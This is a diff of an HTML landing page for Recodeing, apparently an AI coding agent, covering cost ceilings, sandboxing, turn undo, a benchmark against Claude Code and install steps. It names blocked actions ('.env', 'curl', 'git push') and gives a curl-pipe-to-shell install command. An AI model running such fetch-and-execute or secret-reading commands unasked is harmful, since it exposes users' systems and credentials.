-              <line id="edge-quarantine" x1="521" y1="115" x2="594" y2="115" class="sw-edge sw-edge-dash" />
-              <line id="edge-main-out" x1="866" y1="115" x2="924" y2="115" class="sw-edge" />
-
-              <g id="node-main" class="sw-node">
-                <rect x="14" y="88" width="112" height="54" class="sw-box" />
-                <text x="28" y="110" class="sw-title">main</text>
-                <text x="28" y="128" class="sw-meta">HEAD clean</text>
-              </g>
-
-              <g id="node-auth" class="sw-node" data-st="idle">
-                <rect x="256" y="17" width="265" height="54" class="sw-box" />
-                <text x="272" y="38" class="sw-title">wt/worker-auth</text>
-                <text id="st-auth" x="272" y="56" class="sw-meta">standby · isolated worktree</text>
-              </g>
-
-              <g id="node-parser" class="sw-node" data-st="idle">
-                <rect x="256" y="88" width="265" height="54" class="sw-box" />
-                <text x="272" y="109" class="sw-title">wt/worker-parser</text>
-                <text id="st-parser" x="272" y="127" class="sw-meta">standby · isolated worktree</text>
-              </g>
-
-              <g id="node-tests" class="sw-node" data-st="idle">
-                <rect x="256" y="159" width="265" height="54" class="sw-box" />
-                <text x="272" y="180" class="sw-title">wt/worker-tests</text>
-                <text id="st-tests" x="272" y="198" class="sw-meta">standby · isolated worktree</text>
-              </g>
-
-              <g id="node-gate" class="sw-node" data-st="idle">
-                <rect x="628" y="78" width="238" height="74" class="sw-box" />
-                <text x="644" y="102" class="sw-title">HUMAN REVIEW GATE</text>
-                <text id="st-gate" x="644" y="122" class="sw-meta">git push blocked</text>
-                <text id="st-gate2" x="644" y="139" class="sw-meta">awaiting /swarm</text>
-              </g>
-            </svg>
-          </div>
-
-          <div class="undo-rail">
-            <div class="undo-controls">
-              <span class="micro-lbl">ATOMIC TURN CHECKPOINTS // CLI &amp; TUI</span>
-              <div class="undo-btns">
-                <button id="btn-undo" class="hw-key" type="button">&larr; recode undo</button>
-                <button id="btn-redo" class="hw-key" type="button" disabled>recode redo &rarr;</button>
-              </div>
-            </div>
-            <div class="undo-diff" id="undo-diff" data-rev="patched">
-              <div class="diff-head">
-                <code id="undo-turn-id">turn-1798387424352 · src/rate-limit.mjs</code>
-                <span class="badge" id="undo-test-badge">3/3 TESTS PASS</span>
-              </div>
-              <pre class="diff-code" id="undo-code"><span class="d-del">- const list = (this.hits.get(key) ?? []).filter((ts) =&gt; ts &gt;= cutoff);</span>
-<span class="d-add">+ const list = (this.hits.get(key) ?? []).filter((ts) =&gt; ts &gt; cutoff);</span></pre>
-              <p class="undo-truth">
-                Messages, tool calls, results, bounce points, and walk-away events live in SQLite
-                tables that reject updates or deletes; run totals update in place, and the SQLite
-                file is not tamper-evident (you can still edit it directly).
-              </p>
-            </div>
-          </div>
-        </div>
-      </section>
-
-      <section class="unit" aria-labelledby="spec-title">
-        <div class="unit-head">
-          <div>
-            <p class="unit-tag">UNIT 03 // MODEL-AGNOSTIC &middot; SURFACE-AGNOSTIC</p>
-            <h2 id="spec-title">bring your own stack</h2>
-          </div>
-        </div>
-
-        <div class="spec-strip">
-          <div class="spec-row">
-            <span class="spec-key">PLANS &amp; MODELS</span>
-            <div class="spec-vals">
-              <span><strong>Claude plan</strong> (<code>claude-agent</code>)</span>
-              <span><strong>ChatGPT plan</strong> (OAuth)</span>
-              <span><strong>Gemini plan</strong> (<code>gemini-agent</code>)</span>
-              <span>API keys: Anthropic, OpenAI, Gemini, DeepSeek, OpenRouter</span>
-              <span>Local: Ollama, LM Studio</span>
-            </div>
-          </div>
-          <div class="spec-row">
-            <span class="spec-key">SURFACES</span>
-            <div class="spec-vals">
-              <span>Terminal TUI (<code>recode</code>)</span>
-              <span>Native Mac app (<code>recode open</code>, same session)</span>
-              <span>Zed &amp; T3 Code (ACP)</span>
-              <span>VS Code / Cursor / Windsurf (<code>.vsix</code>)</span>
-            </div>
-          </div>
-          <div class="spec-row">
-            <span class="spec-key">ISOLATION</span>
-            <div class="spec-vals">
-              <span>macOS Seatbelt (writes + net + home credentials)</span>
-              <span>Linux Landlock + seccomp (writes + net)</span>
-              <span><code>git push</code> blocked</span>
-              <span>Kani-checked <code>--max-cost</code></span>
-            </div>
-          </div>
-        </div>
-      </section>
-
-      <section class="unit" id="receipts" aria-labelledby="receipts-title">
-        <div class="unit-head">
-          <div>
-            <p class="unit-tag">UNIT 04 // TELEMETRY &amp; LIMITATIONS</p>
-            <h2 id="receipts-title">receipts &amp; sharp edges</h2>
-          </div>
-        </div>
-
-        <div class="chassis receipt-chassis">
-          <span class="ch-tl" aria-hidden="true">+</span>
-          <span class="ch-tr" aria-hidden="true">+</span>
-          <span class="ch-bl" aria-hidden="true">+</span>
-          <span class="ch-br" aria-hidden="true">+</span>
-
-          <div class="receipt-grid">
-            <div class="rec-block">
-              <span class="micro-lbl">32-TASK HARD SUITE // 20 DEC 2026 &middot; 1 MAC &middot; CLAUDE SONNET 5.5</span>
-              <div class="big-nums">
-                <div><span class="big-val val-green">45/64</span><span class="big-sub">Recodeing 1.23.1</span></div>
-                <span class="big-vs">vs</span>
-                <div><span class="big-val val-muted">48/64</span><span class="big-sub">Claude Code 2.1.353</span></div>
-              </div>
-              <div class="bar-pair">
-                <div class="bar-track"><div class="bar-fill bar-green"></div></div>
-                <div class="bar-track"><div class="bar-fill bar-slate"></div></div>
-              </div>
-              <p class="rec-note">
-                <code>&minus;4.7 pp</code> (95% CI: <code>&minus;14.1</code> to <code>+4.7</code>)
-                &mdash; no measured pass-rate difference outside noise.
-                <a href="https://github.com/New1Direction/Recodeing/blob/main/RESULTS_2026-12-20.md">Full results &rarr;</a>
-                &middot;
-                <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/BENCHMARKS.md">Method &rarr;</a>
-              </p>
-            </div>
-
-            <div class="rec-block rec-block-right">
-              <span class="micro-lbl">UNSCRIPTED V1.32.0 WALK-AWAY FIX // CLAUDE PLAN</span>
-              <div class="big-nums">
-                <div><span class="big-val val-green">$0.0296</span><span class="big-sub">29,625 micro-USD · 3/3 pass · 0 secrets</span></div>
-              </div>
-              <p class="rec-note">
-                Patch SHA-256 <code>2952bba09f32c5e6…</code> · <code>.env</code>,
-                <code>curl</code>, and <code>git push</code> blocked live.
-              </p>
-              <div class="rec-actions">
-                <button id="toggle-raw-receipt" class="hw-key" type="button" aria-expanded="false">
-                  [EXPAND RAW JSON RECEIPT]
-                </button>
-                <a class="meta-link" href="https://github.com/New1Direction/Recodeing/blob/main/docs/WALKAWAY_PROOF.md">Full walkthrough &rarr;</a>
-              </div>
-              <pre id="raw-receipt-json" class="raw-json hidden">{
+        <div class="slip-feed" id="receipt">
+          <div class="slip">
+            <dl>
+              <div><dt>For</dt><dd>two bugs in <code>src/rate-limit.mjs</code></dd></div>
+              <div><dt>Patch</dt><dd>+4 −4</dd></div>
+              <div><dt>npm test</dt><dd>3 of 3 pass</dd></div>
+              <div><dt>Secrets in the patch</dt><dd>0</dd></div>
+              <div class="slip-hash"><dt>Patch SHA-256</dt><dd><code>2952bba09f32c5e6a72abe929208d8c4906b1b40c79dab0be4bcb24ad181c23f</code></dd></div>
+            </dl>
+            <p class="slip-cost"><span>Cost</span> <strong>$0.0296</strong></p>
+            <details>
+              <summary>The same receipt as JSON</summary>
+              <pre tabindex="0"><code>{
   "branch": "main",
   "head_sha": "e739f60",
+  "base_ref": "HEAD",
   "diff_sha256": "2952bba09f32c5e6a72abe929208d8c4906b1b40c79dab0be4bcb24ad181c23f",
   "changed_files": ["src/rate-limit.mjs"],
   "insertions": 4,
@@ -576,68 +412,367 @@
   },
   "meter": {
     "model": "claude-agent/claude-sonnet-5-5",
-    "known_cost_micro_usd": 29625
-  }
-}</pre>
+    "known_cost_micro_usd": 29625,
+    "input_tokens": 8,
+    "output_tokens": 1104,
+    "cache_hit_pct": 99.98479029620898
+  },
+  "sandbox_policy": "booth=required · network=deny · gate=workspace"
+}</code></pre>
+              <p><code>gate=workspace</code> is the project’s default. This run used <code>--full-auto</code>.</p>
+            </details>
+          </div>
+        </div>
+      </section>
+
+      <!-- The ceiling -->
+      <section class="ceiling" id="spend" aria-labelledby="spend-title">
+        <div class="scene stay" data-shot="roof">
+          <div class="copy-block">
+            <h2 id="spend-title">The ceiling is a number you set.</h2>
+            <p>
+              A limit that reads the bill afterwards finds out too late. Recodeing prices the next request at its worst
+              case first, and if that could pass your ceiling, it isn’t sent.
+            </p>
+          </div>
+        </div>
+        <div class="scene meter" id="meter" data-shot="meter">
+          <div class="copy-block wide parted">
+            <div class="stay">
+              <div class="tools">
+                <div class="meter-controls" data-live>
+                  <label class="slider" for="ceiling">
+                    <code>--max-cost <output id="ceiling-value" for="ceiling">0.10</output></code>
+                    <input id="ceiling" type="range" min="0.05" max="3" step="0.05" value="0.1" />
+                  </label>
+                  <div class="pills" id="ceiling-presets" role="group" aria-label="Ceilings to try">
+                    <button type="button" data-value="0.1" aria-pressed="true">$0.10</button>
+                    <button type="button" data-value="0.5" aria-pressed="false">$0.50</button>
+                    <button type="button" data-value="2" aria-pressed="false">$2.00</button>
+                  </div>
+                  <div class="switch" role="radiogroup" aria-label="Requests in flight at once">
+                    <label><input type="radio" name="flight" value="1" checked /><span>One at a time</span></label>
+                    <label><input type="radio" name="flight" value="4" /><span>Four at once</span></label>
+                  </div>
+                </div>
+                <div class="tanks">
+                  <div class="tank">
+                    <p class="tank-name">Recodeing checks first</p>
+                    <p id="total-checked"><strong>$0.00</strong> spent. No request was sent.</p>
+                  </div>
+                  <div class="tank">
+                    <p class="tank-name">A limit that checks afterwards</p>
+                    <p id="total-counted"><strong>$0.23</strong> spent, $0.13 past the ceiling.</p>
+                  </div>
+                </div>
+                <p class="sum" id="sum" role="status">
+                  <span><b>0</b> spent</span> <span>+ <b>0</b> in flight</span> <span>+ <b>280,000</b> worst case</span>
+                  <span>&lt;= <b>100,000</b>?</span> <strong>No, so it isn’t sent.</strong>
+                </p>
+              </div>
+            </div>
+            <p class="quiet">
+              A simulation, in millionths of a dollar. Each request has 48&nbsp;KB of input and a 16,000-token reply
+              cap. With an API key and Sonnet 5.5’s list price, that’s $0.28 at worst. A plan ignores the cap, so there
+              the worst case is higher and it stops sooner. What each request really costs here is made up.
+            </p>
+          </div>
+        </div>
+        <div class="scene stay kernel" data-shot="kernel">
+          <div class="copy-block">
+            <pre tabindex="0"><code>spent + in_flight_max + next_worst_case
+    &lt;= limits.max_cost_micro_usd</code></pre>
+            <p>
+              That rule lives in <code>crates/recode-kernel</code>: Rust with <code>no_std</code>, no heap and no
+              <code>unsafe</code>. Kani, a model checker, covers every value every field can hold, in a harness called
+              <code>every_step_keeps_the_limits</code>. It checks the source, not the binary you run, and it counts list
+              prices, not your invoice.
+            </p>
+            <p>
+              Under a ceiling, a model with no known price is refused.
+              <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/KERNEL.md">Read the kernel audit</a>
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <!-- The swarm -->
+      <section class="scene swarm" id="swarm" aria-labelledby="swarm-title" data-shot="swarm">
+        <div class="copy-block parted">
+          <div class="stay">
+            <div class="words">
+              <h2 id="swarm-title">Several workers, <br />a booth each.</h2>
+              <p>
+                In the dashboard and the Mac app, <code>/swarm</code> puts several workers on one goal. Give each its own
+                git worktree, and when one breaks something, it breaks its own copy. The ones that pass stop there and
+                wait for you.
+              </p>
             </div>
           </div>
+          <div class="stay">
+            <div class="tools">
+              <ol class="workers" id="workers">
+                <li>First worker: <span>tests pass, waiting for you</span></li>
+                <li>Second worker: <span>tests fail, stays in its worktree</span></li>
+                <li>Third worker: <span>tests pass, waiting for you</span></li>
+              </ol>
+              <div class="workers-gate" data-live>
+                <button class="button" type="button" id="swarm-merge">Review and merge</button>
+                <p id="swarm-note" role="status">Nothing merges until you press it.</p>
+              </div>
+            </div>
+          </div>
+          <p class="quiet">
+            Worktrees are optional. Without them, the workers share your project folder. Tests run before a merge if
+            you give it the command.
+          </p>
+        </div>
+      </section>
 
-          <div class="sharp-edges">
-            <span class="micro-lbl">KNOWN SHARP EDGES // READ BEFORE INSTALLING</span>
-            <ul class="edge-list">
-              <li>
-                <span class="edge-tag">NO WINDOWS</span>
-                <span>macOS &amp; Linux only. <code>install.ps1</code> targets WSL2 and has not been run on Windows in CI.</span>
-              </li>
-              <li>
-                <span class="edge-tag">AD-HOC MAC APP</span>
-                <span><code>Recodeing.app</code> is ad-hoc signed, not Apple-notarized. The CLI via <code>install.sh</code> or Homebrew has no Gatekeeper warning.</span>
-              </li>
-              <li>
-                <span class="edge-tag">LINUX READS</span>
-                <span>Linux sandboxes restrict writes and network but cannot hide files like macOS Seatbelt. External MCP servers run outside the command sandbox.</span>
-              </li>
-              <li>
-                <span class="edge-tag">MAC APP EXTRAS</span>
-                <span>App Studio, remote agents, and phone pairing keep fewer CLI sandbox defaults. <a href="https://github.com/New1Direction/Recodeing#also-in-this-repository">Exact boundary list &rarr;</a></span>
-              </li>
-            </ul>
+      <!-- The floor -->
+      <section class="scene undo" id="undo" aria-labelledby="undo-title" data-shot="undo">
+        <div class="copy-block parted">
+          <div class="stay">
+            <div class="words">
+              <h2 id="undo-title">Undo a whole turn.</h2>
+              <p>
+                One command puts back the files a turn changed, and another brings the change back. If you’ve edited one
+                of them since, it refuses rather than lose your work. This is the turn from the recording.
+              </p>
+            </div>
+          </div>
+          <div class="stay">
+            <div class="tools">
+              <div class="undo-keys" data-live>
+                <button class="button" type="button" id="undo-back"><code>recode undo</code></button>
+                <button class="button" type="button" id="undo-forth" disabled><code>recode redo</code></button>
+              </div>
+              <p class="undo-line" id="undo-line" role="status">Three of three tests pass.</p>
+            </div>
+          </div>
+          <p class="quiet">
+            It remembers your last 100 turns. It keeps a copy of each file the agent edits, up to 512&nbsp;KB, and of
+            what a shell command changes among a project’s first 1,500 files or 16&nbsp;MB. A change it has no copy of
+            stays, and it names the file. Commits and ignored folders like
+            <code>node_modules</code> stay as well.
+          </p>
+          <p class="quiet">
+            The record stays put. Messages, tool calls, results, compaction points and walk-away events go into SQLite
+            tables that reject updates and deletes. Run totals are ordinary rows, and the file isn’t tamper-evident:
+            open it yourself and you can change anything.
+          </p>
+        </div>
+      </section>
+
+      <!-- The benchmark, as two towers across the water -->
+      <section class="bench" id="bench" aria-labelledby="bench-title" data-shot="bench">
+        <div class="bench-stage">
+          <div class="copy-block parted">
+            <div class="stay">
+              <div class="words">
+                <h2 id="bench-title">The gap to Claude Code is smaller than the noise.</h2>
+                <p>
+                  32 hard tasks, each run twice, on one Mac with Claude Sonnet 5.5, on 20 December 2026. One window is one
+                  run, and it’s lit if the run passed. The same spot in both towers is the same task.
+                </p>
+                <p>
+                  The measured difference is −4.7 points. Its 95% interval runs from −14.1 to +4.7, and zero is inside it,
+                  so this suite found no difference in pass rate.
+                </p>
+              </div>
+            </div>
+            <div class="stay">
+              <div class="tools">
+                <div class="draw" data-live>
+                  <div class="draw-keys">
+                    <button class="button button-quiet" type="button" id="bench-draw">Draw the runs again</button>
+                    <button class="button button-quiet" type="button" id="bench-back" hidden>Show the real count</button>
+                  </div>
+                  <p class="quiet" id="bench-note" role="status">
+                    See the noise yourself: this picks 64 of these pairs of runs at random, some more than once. Ten
+                    thousand draws like it made the interval.
+                  </p>
+                </div>
+                <p class="links">
+                  <a href="https://github.com/New1Direction/Recodeing/blob/main/RESULTS_2026-12-20.md">Every result, and how it was run</a>
+                  <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/BENCHMARKS.md">A cost benchmark you can run yourself</a>
+                </p>
+              </div>
+            </div>
+          </div>
+          <div class="towers">
+            <figure>
+              <figcaption>
+                <strong data-total>45 of 64</strong> Recodeing <span>1.23.1</span>
+                <span data-draw hidden>in this draw</span>
+              </figcaption>
+              <div class="tower" data-tower aria-hidden="true"></div>
+            </figure>
+            <figure>
+              <figcaption>
+                <strong data-total>48 of 64</strong> Claude Code <span>2.1.353</span>
+                <span data-draw hidden>in this draw</span>
+              </figcaption>
+              <div class="tower" data-tower aria-hidden="true"></div>
+            </figure>
+          </div>
+        </div>
+      </section>
+
+      <!-- The directory -->
+      <section class="book" id="models" aria-labelledby="models-title" data-shot="book">
+        <h2 id="models-title">Bring your own model. Stay in your own editor.</h2>
+        <div class="book-pages">
+          <div>
+            <h3>Runs on</h3>
+            <dl class="directory">
+              <div><dt>Claude</dt><dd>your plan</dd></div>
+              <div><dt>ChatGPT</dt><dd>your plan</dd></div>
+              <div><dt>Gemini</dt><dd>your plan</dd></div>
+              <div><dt>Anthropic</dt><dd>your key</dd></div>
+              <div><dt>OpenAI</dt><dd>your key</dd></div>
+              <div><dt>Gemini</dt><dd>your key</dd></div>
+              <div><dt>DeepSeek</dt><dd>your key</dd></div>
+              <div><dt>OpenRouter</dt><dd>your key</dd></div>
+              <div><dt>Ollama</dt><dd>your machine</dd></div>
+              <div><dt>LM Studio</dt><dd>your machine</dd></div>
+            </dl>
+          </div>
+          <div>
+            <h3>Works in</h3>
+            <dl class="directory">
+              <div><dt>Terminal</dt><dd><code>recode</code></dd></div>
+              <div><dt>Mac app</dt><dd><code>recode open</code>, same project</dd></div>
+              <div><dt>Zed</dt><dd>over ACP</dd></div>
+              <div><dt>T3 Code</dt><dd>over ACP</dd></div>
+              <div><dt>VS Code</dt><dd>from a <code>.vsix</code></dd></div>
+              <div><dt>Cursor</dt><dd>from a <code>.vsix</code></dd></div>
+              <div><dt>Windsurf</dt><dd>from a <code>.vsix</code></dd></div>
+              <div><dt>Browser</dt><dd><a href="./app/">try the preview</a></dd></div>
+            </dl>
+            <p class="quiet">
+              The ChatGPT and Gemini plans, Zed and T3 Code have only been tested against stand-ins so far.
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <!-- The limits -->
+      <section class="limits" id="limits" aria-labelledby="limits-title" data-shot="limits">
+        <h2 id="limits-title">Known limits.</h2>
+        <ul>
+          <li>
+            <h3>No Windows build.</h3>
+            <p>macOS and Linux only. <code>install.ps1</code> targets WSL2, and CI hasn’t run it on Windows.</p>
+          </li>
+          <li>
+            <h3>The Mac app isn’t notarized.</h3>
+            <p>
+              <code>Recodeing.app</code> is signed ad hoc, so macOS blocks a copy you download in a browser until you
+              allow it. The install script’s copy and the <code>recode</code> command open normally.
+            </p>
+          </li>
+          <li>
+            <h3>Linux can’t hide files.</h3>
+            <p>Its sandbox stops writes and network. A command there can still read whatever you can read.</p>
+          </li>
+          <li>
+            <h3>Some tools run outside.</h3>
+            <p>
+              External MCP servers are separate programs, and so is the browser Recodeing opens to check a page. The
+              command sandbox holds neither.
+            </p>
+          </li>
+          <li>
+            <h3>New Mac features hold less.</h3>
+            <p>
+              App Studio, remote agents and phone pairing keep fewer of the command line’s sandbox defaults.
+              <a href="https://github.com/New1Direction/Recodeing#also-in-this-repository">See their limits</a>
+            </p>
+          </li>
+        </ul>
+      </section>
+
+      <!-- The last look back -->
+      <section class="end" id="end" aria-labelledby="end-title" data-shot="end">
+        <div class="copy-block wide parted">
+          <div class="stay">
+            <div class="words">
+              <h2 id="end-title">You can close this tab now.</h2>
+              <p>
+                Leave the agent something to do first. It needs a plan you already pay for, an API key or a local model.
+              </p>
+            </div>
+          </div>
+          <div class="stay">
+            <div class="tools">
+              <ol class="steps">
+                <li>
+                  <p>Install it.</p>
+                  <div class="command">
+                    <code id="command-end">curl -fsSL https://<wbr />raw.githubusercontent.com/<wbr />New1Direction/Recodeing/<wbr /><span class="keep">main/install.sh | sh</span></code>
+                    <button class="button copy" data-live type="button" id="copy-end">Copy</button>
+                  </div>
+                </li>
+                <li>
+                  <p><label for="repo">Pick a repository.</label></p>
+                  <form class="repo" data-live id="repo-form">
+                    <span class="peek" id="peek" aria-hidden="true"></span>
+                    <span class="repo-host" aria-hidden="true">github.com/</span>
+                    <input
+                      id="repo"
+                      name="repo"
+                      type="text"
+                      placeholder="owner/repository"
+                      autocomplete="off"
+                      autocapitalize="off"
+                      autocorrect="off"
+                      spellcheck="false"
+                      maxlength="140"
+                      aria-describedby="repo-note"
+                    />
+                    <button class="button button-quiet" type="submit">Get the commands</button>
+                  </form>
+                  <p class="quiet" data-live id="repo-note" role="status">
+                    Or open a terminal in a project you already have.
+                  </p>
+                </li>
+                <li>
+                  <p>Give it a task and leave.</p>
+                  <div class="command">
+                    <code id="command-run">recode --full-auto -p "make the failing tests pass"</code>
+                    <button class="button button-quiet copy" data-live type="button" id="copy-run">Copy</button>
+                  </div>
+                  <p>
+                    <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/TRY_IT.md">Follow the quickstart</a>
+                  </p>
+                </li>
+              </ol>
+            </div>
           </div>
         </div>
       </section>
     </main>
 
-    <footer class="inst-footer">
-      <div class="footer-inner">
-        <div class="footer-links">
-          <a href="./docs/">Documentation</a>
-          <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/WALKAWAY_PROOF.md">Walk-Away proof</a>
-          <a href="https://github.com/New1Direction/Recodeing/blob/main/CHANGELOG.md">Changelog (v1.36.0)</a>
-          <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/SAFETY.md">Safety and boundaries</a>
-          <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/BENCHMARKS.md">Benchmark method</a>
-          <a href="https://github.com/New1Direction/Recodeing">GitHub</a>
-          <span class="footer-lic">MIT or Apache 2.0</span>
-        </div>
-        <button id="toggle-help" class="hw-key" type="button" aria-expanded="false">
-          [? SHORTCUTS]
-        </button>
-      </div>
+    <footer class="foot">
+      <nav aria-label="Footer">
+        <a href="./docs/">Documentation</a>
+        <a href="./app/">Browser preview</a>
+        <a href="https://github.com/New1Direction/Recodeing">GitHub</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/TRY_IT.md">Quickstart</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/SAFETY.md">Safety and boundaries</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/KERNEL.md">Kani kernel audit</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/WALKAWAY_PROOF.md">Walk-away proof</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/RESULTS_2026-12-20.md">Benchmark results</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/docs/BENCHMARKS.md">Cost benchmark</a>
+        <a href="https://github.com/New1Direction/Recodeing/blob/main/CHANGELOG.md">Changelog (v1.36.0)</a>
+      </nav>
+      <p>Open source under MIT or Apache 2.0.</p>
     </footer>
 
-    <div id="shortcut-hud" class="hud hidden" role="dialog" aria-label="Keyboard shortcuts">
-      <div class="hud-box">
-        <div class="hud-head">
-          <span>KEYBOARD TELEMETRY</span>
-          <button id="close-help" class="hw-key" type="button">[ESC]</button>
-        </div>
-        <ul class="hud-list">
-          <li><kbd>1</kbd>&ndash;<kbd>6</kbd><span>Fire containment command in rig</span></li>
-          <li><kbd>o</kbd><span>Toggle macOS Seatbelt / Linux Landlock</span></li>
-          <li><kbd>c</kbd><span>Toggle CRT scanline overlay</span></li>
-          <li><kbd>m</kbd><span>Toggle Web Audio SFX</span></li>
-          <li><kbd>?</kbd><span>Show / hide this panel</span></li>
-        </ul>
-      </div>
+    <div class="away" id="away" role="status" hidden>
+      <p id="away-text"></p>
+      <button type="button" id="away-close">Close</button>
     </div>
   </body>
 </html>
